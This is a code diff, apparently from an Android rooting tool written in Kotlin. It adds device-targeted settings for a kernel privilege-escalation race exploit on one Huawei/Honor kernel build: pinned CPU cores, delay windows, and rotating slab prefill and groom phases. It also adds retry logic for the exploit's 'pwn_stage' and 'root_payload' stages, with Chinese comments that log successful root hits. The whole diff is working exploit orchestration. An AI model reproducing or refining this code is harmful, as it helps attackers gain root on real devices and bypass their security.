@@ -868,6 +868,24 @@ done
         fun killPwn() {
             exec("pkill -x pwn_stage 2>/dev/null; pkill -x root_payload 2>/dev/null")
         }
+        // 【2026-12-24 LGE-AN00 5.10.236 g49e82b2e0691 定向提权策略】
+        // 20:03 日志实证：该机三次 Stage B race 命中（19:15 成功 + 20:03 两轮）全部在
+        // CPU 组合 {2,3,6,4} 上、5~8 秒内打出 root=1 rmem=0；离开第 0 组扫其余 29 组
+        // 7 分半一次未中。失败点是 Stage A cross-cache 读回 'B' 哨兵（0x4242…）：
+        // 固定 prefill=2560 在 slab 相位不对时重跑同相位永远 'B'，且原逻辑只重试 2 次就
+        // 放任全表扫描到超时。故该内核改为：锁定 {2,3,6,4} 非扫描模式 + 高命中 delay 窗口
+        // （每 8 个一组都含 44/64/76 且轮转位置，64 个 delay × 8 pass = 512 次/轮覆盖
+        // 全部 8 组 lead/qlag）+ 'B' 毒化/本轮扫完时轮换 prefill/groom 相位继续重试。
+        val lgeTargeted = deviceInfo().kernel.contains("g49e82b2e0691")
+        val lgeDelays = "44,40,48,64,56,76,68,72,48,44,56,68,64,72,76,80,56,68,44,72,80,64,40,76,76,68,72,44,80,40,64,48,72,76,80,40,44,48,56,64,64,80,76,40,48,44,56,68,40,64,48,76,56,68,44,72,48,56,64,68,76,72,80,44"
+        fun lgeEnv(phase: Int): String {
+            val prefills = intArrayOf(2560, 2304, 2816, 2176, 2944, 2432, 2688)
+            val grooms = intArrayOf(40, 25, 60, 45, 30)
+            val p = prefills[phase % prefills.size]
+            val g = grooms[phase % grooms.size]
+            return "env REBIRTH_CPUS=2,3,6,4 REBIRTH_TIMING=1 REBIRTH_PASSES=8 " +
+                "REBIRTH_DELAYS=$lgeDelays REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+        }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
             // 会让 setsid 把 "REBIRTH_SCAN=1" 当作可执行文件名，报 No such file 后什么都没跑。
@@ -975,20 +993,44 @@ done
                     val hitRaceButSampleFailed = terminal.contains("QUARANTINE") &&
                         terminal.contains("stage A leak invalid") &&
                         execSafe("grep -aE 'STEP_ROOT|root=1' $DEV/pwn_auto.log | head -1").trim().isNotEmpty()
-                    if (hitRaceButSampleFailed && quarantineRetries < 2) {
+                    val maxQuarantine = if (lgeTargeted) 6 else 2
+                    if (hitRaceButSampleFailed && quarantineRetries < maxQuarantine) {
                         quarantineRetries++
                         // 【2026-12-21 实测纠错】不要把 QUARANTINE 的“最后一次 STEP”当成成功点。
                         // MAG 17:15/19:19 与 ELI 10:21/11:30 的真实成功都来自全量扫描原表，
                         // 而 QUARANTINE 前一行常是半命中（pooo=1 rmem=1344），缩成单组合单 delay
                         // 只会反复半命中。这里改为重启完整全量扫描：成功组合仍前置，delay/端口映射不变，
                         // 多数成功点在 attempt=12/29/55/61，重启成本很低。
-                        onProgress("竞态已命中但二次采样偶发失效，自动重启全量扫描重试 $quarantineRetries/2…")
+                        // 【2026-12-24 LGE】LGE 已锁定高命中参数，'B' 哨兵根因是 slab 相位不匹配，
+                        // 重试必须轮换 prefill/groom 相位，否则 2560/40 同相位重跑仍是 'B'。
+                        onProgress(
+                            if (lgeTargeted)
+                                "竞态已命中但 Stage A 读回 'B' 哨兵，轮换 prefill/groom 相位重试 $quarantineRetries/$maxQuarantine…"
+                            else
+                                "竞态已命中但二次采样偶发失效，自动重启全量扫描重试 $quarantineRetries/$maxQuarantine…"
+                        )
                         // 重试前把本次 Stage A 采样细节（STEPSCAN/STEPRING/STEPPIPE/STAGEA_INVALID）写进日志，
                         // 否则 STAGEA_INVALID 失败时日志里只有一行结果，看不到 recv/errno/slide 细节。
                         dumpDiagnostics(terminal)
                         killPwn()
-                        Thread.sleep(500)
-                        startStage(env)
+                        // LGE 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
+                        Thread.sleep(if (lgeTargeted) 1500 else 500)
+                        startStage(if (lgeTargeted) lgeEnv(quarantineRetries) else env)
+                        stageAReady = false
+                        lastProgress = ""
+                        hasProgress = false
+                        lastAttempt = -1
+                        lastChange = System.currentTimeMillis()
+                        continue
+                    }
+                    // LGE 定向参数一轮（512 次）扫完且总预算仍充足时，换 prefill/groom 相位继续下一轮
+                    if (lgeTargeted && terminal.contains("STEP_ALL_FAILED") &&
+                        System.currentTimeMillis() + 20_000L < deadline) {
+                        quarantineRetries++
+                        onProgress("定向参数本轮扫完，轮换 Stage A 相位继续重试 ($quarantineRetries)…")
+                        killPwn()
+                        Thread.sleep(1500)
+                        startStage(lgeEnv(quarantineRetries))
                         stageAReady = false
                         lastProgress = ""
                         hasProgress = false
@@ -1019,7 +1061,11 @@ done
                     if (a > 0 && lastAttempt > 0 && a < lastAttempt) {
                         // attempt 号回绕（如 103→1）：payload 每组 CPU 组合内部 attempt 从 0 重新编号，
                         // 说明切换到下一组 CPU 组合（不是整个 32 组合扫描表跑完）。
-                        onProgress("切换下一组 CPU 组合（attempt $lastAttempt→$a）…")
+                        // LGE 定向模式只跑固定 {2,3,6,4}，回绕代表新一轮 64 delay 扫描。
+                        onProgress(
+                            if (lgeTargeted) "新一轮延迟/时序扫描（attempt $lastAttempt→$a）…"
+                            else "切换下一组 CPU 组合（attempt $lastAttempt→$a）…"
+                        )
                     }
                     if (a > 0) lastAttempt = a
                     lastProgress = latest
@@ -1080,11 +1126,19 @@ done
         // 4 分钟超时只扫到约 20/32 个组合（19:31 日志实证：0 命中即超时）。
         // crow 平台放宽到 8 分钟保证完整扫描表至少跑完一轮；其他内核保持 4 分钟。
         val exploitTimeoutMs = if (slowSoc) 8 * 60 * 1000L else 4 * 60 * 1000L
-        runStage(
-            "env REBIRTH_SCAN=1 REBIRTH_TIMING=1$gfddTune ",
-            "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
-            exploitTimeoutMs, 20_000L, fatalOnMiss = true
-        )
+        if (lgeTargeted) {
+            runStage(
+                lgeEnv(0),
+                "启动 pwn_stage（LGE 定向：锁定 CPU 2/3/6/4 + 高命中 delay 窗口）…",
+                exploitTimeoutMs, 20_000L, fatalOnMiss = true
+            )
+        } else {
+            runStage(
+                "env REBIRTH_SCAN=1 REBIRTH_TIMING=1$gfddTune ",
+                "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
+                exploitTimeoutMs, 20_000L, fatalOnMiss = true
+            )
+        }
     }
 
     /**
